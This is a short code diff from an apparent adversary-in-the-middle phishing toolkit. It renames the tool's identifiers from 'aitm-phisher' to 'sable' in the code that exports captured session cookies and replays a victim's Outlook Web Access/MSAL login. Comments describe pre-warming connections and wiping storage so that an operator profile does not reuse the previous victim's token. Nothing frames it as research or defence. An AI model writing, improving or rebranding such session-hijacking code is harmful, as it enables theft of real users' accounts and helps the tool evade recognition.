@@ -48,7 +48,7 @@ function buildJsonExport({ session, phishlet, snapshot, cookies, request }) {
     if (c.kind === 'session' && !(c.name in sessionArtefacts)) sessionArtefacts[c.name] = c.value;
   }
   return {
-    format: 'aitm-phisher/session@1',
+    format: 'sable/session@1',
     exportedAt: new Date().toISOString(),
     session: {
       id: session.id,
@@ -252,10 +252,10 @@ class LiveSessionStore {
     // boots, then go. A cold first contact makes the OWA/MSAL bootstrap lose the
     // race and drift to the marketing page; a warm connection makes the replay
     // deterministic. The warm request is a subresource, so the app does not run.
-    // Land on `/.aitm/reset` first (same origin as the app) so the proxy wipes
+    // Land on `/.sable/reset` first (same origin as the app) so the proxy wipes
     // this origin's client storage before the app boots - without it a reused
     // operator profile reuses the previous victim's cached MSAL token.
-    const resetUrl = `${origin}/.aitm/reset?to=${encodeURIComponent(target)}`;
+    const resetUrl = `${origin}/.sable/reset?to=${encodeURIComponent(target)}`;
     const html = '<!doctype html><html><head><meta charset="utf-8"><title>Opening…</title>'
       + `<link rel="preconnect" href="${origin}" crossorigin>`
       + '</head><body><script>'
